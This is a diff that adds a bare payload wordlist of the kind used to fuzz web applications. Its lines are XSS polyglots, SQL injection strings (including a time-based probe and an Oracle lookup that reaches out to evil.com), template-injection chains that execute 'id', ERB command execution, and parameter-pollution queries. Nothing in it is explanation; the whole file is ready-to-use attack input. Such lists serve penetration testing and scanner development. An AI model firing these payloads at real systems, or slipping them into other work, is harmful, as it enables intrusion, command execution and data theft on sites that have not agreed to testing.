@@ -1,0 +1,21 @@
+<s>000'")};--//
+"><img src=x onerror=alert(1)>
+javascript:/*--></title></style></textarea></script></pre><svg onload=alert(1)//>
+';alert(String.fromCharCode(88,83,83))//\';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//\"-alert(String.fromCharCode(88,83,83))//</script>
+' OR 1=1 --
+' AND 1=utl_inaddr.get_host_address('evil.com') --
+' AND (SELECT 1 FROM PG_SLEEP(5)) --
+1' UNION SELECT 1,2,3,4,5,6,7,8,9,10 --
+{{ 7*7 }}
+[[5*5]]
+{{ self.__class__.__mro__[2].__subclasses__()[40]('id').read() }}
+#set($x="")
+#set($e=$utils.escape.html) $e.class
+?id=1&id=2
+?q=a&q=b
+?action=show&action=delete
+?id[name]=admin&id[password]=...
+?user[id]=1&user[id]=2
+?user_id=1&commit=Submit
+?query=<%= system("id") %>
+<%= `ls` %>
